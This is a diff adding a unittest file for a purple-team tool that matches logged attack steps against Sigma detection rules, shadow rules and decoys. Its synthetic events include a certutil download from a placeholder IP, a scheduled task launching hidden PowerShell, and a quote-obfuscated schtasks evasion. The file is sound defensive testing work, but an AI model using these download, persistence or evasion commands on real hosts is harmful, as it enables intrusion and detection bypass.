@@ -1,0 +1,260 @@
+"""A run of one's own (tools/ownrun.py, `rasd evidence --steps`): steps bound to an export, the rules that fire, what was expected."""
+import json
+import subprocess
+import sys
+import tempfile
+import unittest
+from datetime import datetime, timedelta
+from pathlib import Path
+
+import yaml
+
+ROOT = Path(__file__).resolve().parent.parent
+sys.path.insert(0, str(ROOT / "tools"))
+
+import ownrun  # noqa: E402
+
+BOARD = ROOT / "purple" / "evasion_board" / "azure-20261209-quoted"
+SCHTASKS = "T1053.005_schtasks_suspicious_creation"
+SHADOW = f"{SCHTASKS}.quote_inside_switch_or_action"
+T0 = datetime(2026, 12, 9, 15, 0, 0)
+MINE = r"""title: Certutil Fetches A File
+id: 5d2f0a53-7f0b-4a8e-9a55-0d6c1f2f8a11
+logsource:
+  category: process_creation
+  product: windows
+detection:
+  selection_img:
+    Image|endswith: '\certutil.exe'
+  selection_cli:
+    CommandLine|contains: '-urlcache'
+  condition: selection_img and selection_cli
+level: medium
+"""
+
+
+def iso(t: datetime) -> str:
+    return t.strftime("%Y-%m-%dT%H:%M:%S.000Z")
+
+
+def process(t: datetime, command: str, image: str = "C:\\Windows\\System32\\schtasks.exe", host: str = "FS01.lab.local", **more) -> dict:
+    return {"TimeCreated": iso(t), "Channel": "Microsoft-Windows-Sysmon/Operational", "EventID": 1, "Computer": host, "Image": image,
+            "OriginalFileName": image.rsplit("\\", 1)[-1], "CommandLine": command, "User": "LAB\\tester",
+            "ParentImage": "C:\\Windows\\System32\\cmd.exe", **more}
+
+
+def board_export() -> list[dict]:
+    steps = json.loads((BOARD / "board.json").read_text(encoding="utf-8-sig"))
+    rows = []
+    for s in steps:
+        rows.append(process(datetime.strptime(s["start_utc"][:19], "%Y-%m-%dT%H:%M:%S"), s["command_line"]))
+        rows.append(process(datetime.strptime(s["end_utc"][:19], "%Y-%m-%dT%H:%M:%S"),
+                            f'"C:\\Windows\\System32\\schtasks.exe" /delete /tn {s["marker"]}_x /f'))
+    return rows
+
+
+def judged(steps: list[dict], events: list[dict], rules: list[dict] | None = None, **more) -> dict:
+    with tempfile.TemporaryDirectory() as tmp:
+        path = Path(tmp) / "steps.json"
+        path.write_text(json.dumps(steps), encoding="utf-8")
+        read = ownrun.read_steps(path)
+    doc = ownrun.assess(read, events, [*ownrun.library_rules(), *(rules or [])], **more)
+    return {r["id"]: r for r in doc["steps"]} | {"_doc": doc}
+
+
+class TheBoardAsARun(unittest.TestCase):
+    """The kept board, read from an export of its records, gives the verdicts the lab's Splunk gave."""
+
+    @classmethod
+    def setUpClass(cls):
+        cls.doc = ownrun.assess(ownrun.read_steps(BOARD / "board.json"), board_export(), ownrun.library_rules())
+        cls.kept = {s["id"]: s for s in json.loads((BOARD / "result.json").read_text(encoding="utf-8"))["steps"]}
+
+    def test_every_step_is_bound_to_its_own_record_and_comes_out_as_on_the_board(self):
+        self.assertEqual(self.doc["counts"]["as expected"], 6)
+        for row in self.doc["steps"]:
+            kept = self.kept[row["id"]]
+            fired = {f["key"] for f in row["fired"]}
+            self.assertEqual(row["records"], 1, "the run's marker is on every step and binds none of them")
+            self.assertEqual(SCHTASKS in fired, kept["rule_fired"], row["id"])
+            self.assertEqual(SHADOW in fired, kept["shadows"]["quote_inside_switch_or_action"], row["id"])
+
+    def test_a_step_names_what_it_expects_by_its_kind(self):
+        steps = {s["id"]: s for s in ownrun.read_steps(BOARD / "board.json")}
+        self.assertEqual(steps["schtasks.quoted_whole"]["expect"], [SCHTASKS])
+        self.assertEqual((steps["schtasks.quote_in_switch"]["expect"], steps["schtasks.quote_in_switch"]["quiet"]), ([SHADOW], [SCHTASKS]))
+        self.assertTrue(steps["schtasks.quoted_benign"]["nothing"])
+        self.assertEqual(steps["schtasks.quoted_benign"]["markers"], [])
+
+    def test_a_record_that_fires_is_counted_as_a_canary_s_when_it_carries_a_token(self):
+        row = next(r for r in self.doc["steps"] if r["id"] == "schtasks.quoted_whole")
+        self.assertEqual(row["fired"][0]["canary"], 1)
+
+
+class OwnSteps(unittest.TestCase):
+    def setUp(self):
+        self.fetch = 'certutil.exe -urlcache -split -f http://203.0.113.7/a.txt C:\\Users\\Public\\a.txt'
+        self.events = [process(T0 + timedelta(seconds=3), self.fetch, "C:\\Windows\\System32\\certutil.exe"),
+                       process(T0 + timedelta(minutes=5, seconds=2), "certutil.exe -hashfile C:\\Windows\\notepad.exe", "C:\\Windows\\System32\\certutil.exe"),
+                       process(T0 + timedelta(minutes=9), 'schtasks /create /tn Upd /tr "powershell -w hidden -f C:\\ProgramData\\u.ps1" /sc onlogon'),
+                       process(T0 + timedelta(minutes=20), "whoami /all", "C:\\Windows\\System32\\whoami.exe", host="WS02.lab.local")]
+        import yaml
+        self.mine = [{"key": "certutil_fetch", "kind": "yours", "title": "Certutil Fetches A File", "rule": yaml.safe_load(MINE),
+                      "names": {"certutil_fetch", "certutil_fetch.yml", "certutil fetches a file", "5d2f0a53-7f0b-4a8e-9a55-0d6c1f2f8a11"}}]
+
+    def step(self, **over) -> dict:
+        return {"id": "fetch", "host": "FS01", "start": iso(T0), "command_line": self.fetch, **over}
+
+    def test_a_rule_of_one_s_own_is_named_by_its_title_its_id_or_its_file(self):
+        for name in ("Certutil Fetches A File", "certutil_fetch", "certutil_fetch.yml", "5D2F0A53-7f0b-4a8e-9a55-0d6c1f2f8a11"):
+            row = judged([self.step(expect=[name])], self.events, self.mine)["fetch"]
+            self.assertEqual((row["verdict"], [f["key"] for f in row["fired"]]), ("as expected", ["certutil_fetch"]), name)
+            self.assertEqual(row["fired"][0]["kind"], "yours")
+
+    def test_a_rule_that_was_expected_and_stayed_quiet_says_which_selection_did_not_match(self):
+        row = judged([self.step(id="hash", start=iso(T0 + timedelta(minutes=5)), command_line="certutil.exe -hashfile C:\\Windows\\notepad.exe",
+                                expect="certutil_fetch")], self.events, self.mine)["hash"]
+        self.assertEqual(row["verdict"], "not as expected")
+        self.assertEqual(row["missed"], [{"rule": "certutil_fetch", "why": "its record was read and the rule did not match: selection_cli"}])
+
+    def test_a_step_with_no_record_says_whether_the_host_wrote_anything_then(self):
+        row = judged([self.step(id="gone", command_line="certutil.exe -decode a b", expect="certutil_fetch")], self.events, self.mine)["gone"]
+        self.assertEqual((row["records"], row["missed"][0]["why"]), (0, "no record of the step is in the export"))
+        self.assertIn("1 record(s) of fs01 are in its time and none carries its command line or marker", row["seen"])
+        row = judged([self.step(id="dark", host="DC09", expect="certutil_fetch")], self.events, self.mine)["dark"]
+        self.assertEqual(row["seen"], "no record of dc09 in its time is in the export")
+
+    def test_a_library_rule_and_its_reason_when_the_step_s_records_are_of_another_log(self):
+        row = judged([self.step(expect=["T1685.005_security_log_cleared", "certutil_fetch"])], self.events, self.mine)["fetch"]
+        self.assertEqual([m["rule"] for m in row["missed"]], ["T1685.005_security_log_cleared"])
+        self.assertEqual(row["missed"][0]["why"], "the step's records are of process_creation; the rule reads windows/security")
+
+    def test_a_harmless_twin_expects_nothing_and_a_rule_named_quiet_must_stay_so(self):
+        twin = self.step(id="twin", host="WS02", start=iso(T0 + timedelta(minutes=20)), command_line="whoami /all", expect="none")
+        self.assertEqual(judged([twin], self.events, self.mine)["twin"]["verdict"], "as expected")
+        loud = judged([self.step(expect="none")], self.events, self.mine)["fetch"]
+        self.assertEqual((loud["verdict"], loud["fired_unexpectedly"]), ("not as expected", ["certutil_fetch"]))
+        held = judged([self.step(quiet=["certutil_fetch"])], self.events, self.mine)["fetch"]
+        self.assertEqual((held["verdict"], held["fired_unexpectedly"]), ("not as expected", ["certutil_fetch"]))
+
+    def test_a_step_that_asks_for_nothing_is_told_what_fired(self):
+        rows = judged([self.step(), self.step(id="task", start=iso(T0 + timedelta(minutes=9)), marker="/tn Upd", command_line=None),
+                       self.step(id="idle", host="WS02", start=iso(T0 + timedelta(minutes=20)), command_line="whoami /all")], self.events, self.mine)
+        self.assertEqual((rows["fetch"]["verdict"], rows["task"]["verdict"], rows["idle"]["verdict"]), ("fired", "fired", "quiet"))
+        self.assertEqual([f["key"] for f in rows["task"]["fired"]], [SCHTASKS])
+
+    def test_a_step_with_neither_command_line_nor_marker_is_bound_by_time_alone_and_says_so(self):
+        row = judged([{"id": "window", "host": "FS01", "start": iso(T0), "end": iso(T0 + timedelta(minutes=6))}], self.events, self.mine)["window"]
+        self.assertEqual((row["bound_by"], row["records"]), ("time alone", 2))
+        self.assertIn("bound by time alone", row["seen"])
+
+    def test_a_rule_nobody_gave_is_not_judged(self):
+        row = judged([self.step(expect="a rule that is nowhere")], self.events, self.mine)["fetch"]
+        self.assertEqual((row["verdict"], row["unknown_rules"]), ("not judged", ["a rule that is nowhere"]))
+
+    def test_the_siem_s_alert_is_tied_to_the_step_by_rule_host_and_time(self):
+        alerts = [{"_time": iso(T0 + timedelta(minutes=6)), "search_name": "Corp - Certutil Fetches A File", "host": "FS01"},
+                  {"_time": iso(T0 + timedelta(minutes=6)), "search_name": "Corp - Certutil Fetches A File", "host": "WS02"},
+                  {"_time": iso(T0 + timedelta(hours=3)), "search_name": "Corp - Certutil Fetches A File", "host": "FS01"}]
+        row = judged([self.step(expect="certutil_fetch")], self.events, self.mine, alerts=alerts)["fetch"]
+        self.assertEqual(row["raised"], [{"rule": "certutil_fetch", "alert": "corp - certutil fetches a file",
+                                          "at": "2026-12-09T15:06:00Z", "seconds": 360.0}])
+        self.assertEqual(judged([self.step(expect="certutil_fetch")], self.events, self.mine, alerts=[])["fetch"]["raised"], [])
+
+
+class TheFile(unittest.TestCase):
+    def read(self, name: str, text: str) -> list[dict]:
+        with tempfile.TemporaryDirectory() as tmp:
+            path = Path(tmp) / name
+            path.write_text(text, encoding="utf-8")
+            return ownrun.read_steps(path)
+
+    def test_yaml_csv_json_lines_and_a_steps_key_are_read(self):
+        yml = self.read("run.yml", "steps:\n  - id: one\n    host: [FS01.lab.local, DC01]\n    start: 2026-12-09T15:00:00Z\n    expect: none\n")
+        self.assertEqual((yml[0]["hosts"], yml[0]["nothing"], (yml[0]["end"] - yml[0]["start"]).seconds), (["fs01", "dc01"], True, 60))
+        rows = self.read("run.csv", "name,host,start_utc,end_utc,command,expect\none,FS01,2026-12-09T15:00:00Z,2026-12-09T15:00:05Z,whoami,a; b\n")
+        self.assertEqual((rows[0]["id"], rows[0]["command_line"], rows[0]["expect"]), ("one", "whoami", ["a", "b"]))
+        lines = self.read("run.jsonl", '{"id": "one", "host": "FS01", "start": "2026-12-09 15:00:00"}\n{"id": "two", "host": "FS01", "start": "2026-12-09 15:01:00"}\n')
+        self.assertEqual([s["id"] for s in lines], ["one", "two"])
+
+    def test_a_file_that_is_not_a_run_is_refused_with_the_reason(self):
+        for name, text, why in (("a.json", "{}", "a run is a list of steps"), ("a.json", '[{"id": "x", "start": "2026-12-09T15:00:00Z"}]', "no host"),
+                                ("a.json", '[{"id": "x", "host": "h", "start": "yesterday"}]', "is not a time"),
+                                ("a.json", '[{"id": "x", "host": "h", "start": "2026-12-09T15:00:00Z", "end": "2026-12-09T14:00:00Z"}]', "ends before it starts"),
+                                ("a.json", '[{"id": "x", "host": "h", "start": "2026-12-09T15:00:00Z"}, {"id": "x", "host": "h", "start": "2026-12-09T15:00:00Z"}]', "share one id"),
+                                ("a.yml", "steps: [1, 2", "a.yml")):
+            with self.assertRaises(ownrun.RunError) as caught:
+                self.read(name, text)
+            self.assertIn(why, str(caught.exception))
+
+
+class CommandLine(unittest.TestCase):
+    def run_it(self, *argv: str) -> subprocess.CompletedProcess:
+        return subprocess.run([sys.executable, str(ROOT / "rasd.py"), "evidence", *argv], capture_output=True, text=True, encoding="utf-8")
+
+    def test_the_board_read_from_an_export_and_a_rule_of_one_s_own_beside_it(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            export, rule, out, data = (Path(tmp) / n for n in ("export.jsonl", "certutil_fetch.yml", "run.md", "run.json"))
+            export.write_text("".join(json.dumps(e) + "\n" for e in board_export()), encoding="utf-8")
+            rule.write_text(MINE, encoding="utf-8")
+            done = self.run_it("--steps", str(BOARD / "board.json"), "--logs", str(export), "--rules", str(rule), "--out", str(out), "--json", str(data))
+            self.assertEqual(done.returncode, 0, done.stdout + done.stderr)
+            self.assertIn("6 as expected", done.stdout)
+            self.assertIn("1 of yours", done.stdout)
+            doc = json.loads(data.read_text(encoding="utf-8"))
+            self.assertEqual((doc["counts"]["as expected"], doc["rules"]["yours"]), (6, 1))
+            page = out.read_text(encoding="utf-8")
+            self.assertIn("| schtasks.quoted_benign | fs01 | 2026-12-09T15:43:13Z | 1 record(s) | nothing | as expected |", page)
+            self.assertIn("## What this does not say", page)
+            steps = Path(tmp) / "steps.yml"
+            steps.write_text("- id: missed\n  host: FS01\n  start: 2026-12-09T15:41:57Z\n  command_line: nothing ran this\n  expect: certutil_fetch\n", encoding="utf-8")
+            missed = self.run_it("--steps", str(steps), "--logs", str(export), "--rules", str(rule))
+            self.assertEqual(missed.returncode, 1)
+            self.assertIn("expected and quiet", missed.stdout)
+
+    def test_inputs_that_do_not_add_up_are_refused(self):
+        self.assertEqual(self.run_it("--steps", str(BOARD / "board.json")).returncode, 2)
+        self.assertEqual(self.run_it("--steps", "no-such-file.yml", "--logs", str(BOARD / "board.json")).returncode, 2)
+        self.assertEqual(self.run_it("--rules", "x.yml", "--check").returncode, 2)
+
+
+class WhatOneAnswerGivesTheNext(unittest.TestCase):
+    """samples/own: a rule, decoys and a run of one's own; what two entries write is what the third reads."""
+    OWN = ROOT / "samples" / "own"
+
+    def rasd(self, *argv: str) -> subprocess.CompletedProcess:
+        return subprocess.run([sys.executable, str(ROOT / "rasd.py"), *argv], capture_output=True, text=True, encoding="utf-8", cwd=ROOT)
+
+    def test_the_sample_run_reads_as_expected_against_the_library_and_the_sample_rule(self):
+        done = self.rasd("evidence", "--steps", str(self.OWN / "run.yml"), "--logs", str(self.OWN / "run-export.jsonl"),
+                         "--rules", str(self.OWN / "schtasks_cmd.yml"))
+        self.assertEqual(done.returncode, 0, done.stdout + done.stderr)
+        self.assertIn("3 as expected · 0 not as expected", done.stdout)
+        self.assertIn("quote_inside_switch_or_action (shadow)", done.stdout)
+
+    def test_shadows_and_decoy_rules_written_by_their_entries_are_read_against_the_same_run(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            shadows, decoys, steps = Path(tmp) / "shadows", Path(tmp) / "decoys", Path(tmp) / "run.yml"
+            export = str(self.OWN / "run-export.jsonl")
+            made = self.rasd("shadow", str(self.OWN / "schtasks_cmd.yml"), "--export", export, "--out", str(shadows))
+            self.assertEqual(made.returncode, 0, made.stdout + made.stderr)
+            self.assertIn("in your export: 1 hit(s)", made.stdout)
+            planted = self.rasd("deceive", "--mine", str(self.OWN / "decoys.yml"), "--export", export, "--out", str(decoys))
+            self.assertEqual(planted.returncode, 0, planted.stdout + planted.stderr)
+            self.assertIn("5 of 5 rules proven · 1 decoy(s) touched in your export", planted.stdout)
+            steps.write_text(yaml.safe_dump({"steps": [
+                {"id": "quoted switch", "host": "WS07.corp.example", "start": "2026-12-09T10:05:00Z",
+                 "command_line": 'schtasks /cr"eate" /tn Updater2 /tr "cmd.exe /c C:\\ProgramData\\u.cmd" /sc onlogon',
+                 "expect": "schtasks_cmd.quotes_inside_words", "quiet": "schtasks_cmd"},
+                {"id": "decoy logon", "host": "DC01.corp.example", "start": "2026-12-09T10:15:00Z", "marker": "svc_old_backup",
+                 "expect": "decoys.account"}]}), encoding="utf-8")
+            done = self.rasd("evidence", "--steps", str(steps), "--logs", export, "--rules", str(self.OWN / "schtasks_cmd.yml"),
+                             str(shadows), str(decoys))
+            self.assertEqual(done.returncode, 0, done.stdout + done.stderr)
+            self.assertIn("2 as expected · 0 not as expected", done.stdout)
+            self.assertIn("schtasks_cmd.quotes_inside_words (yours)", done.stdout)
+            self.assertIn("decoys.account (yours)", done.stdout)
+
+
+if __name__ == "__main__":
+    unittest.main()
